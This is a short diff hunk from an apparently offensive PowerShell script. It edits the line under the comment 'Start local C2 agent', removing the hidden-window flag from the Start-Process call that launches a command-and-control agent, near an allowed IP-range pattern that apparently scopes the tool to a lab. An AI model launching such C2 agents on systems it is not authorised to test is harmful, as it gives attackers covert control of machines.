@@ -133,7 +133,7 @@ try {
     } | Out-Null
 
     # Start local C2 agent
-    Start-Process -FilePath $C2Path -WindowStyle Hidden  -ErrorAction SilentlyContinue
+    Start-Process -FilePath $C2Path -ErrorAction SilentlyContinue
 
     $allowedRangesPattern = "192.168.7[0-4].*"
     $selfMachine = $env:COMPUTERNAME
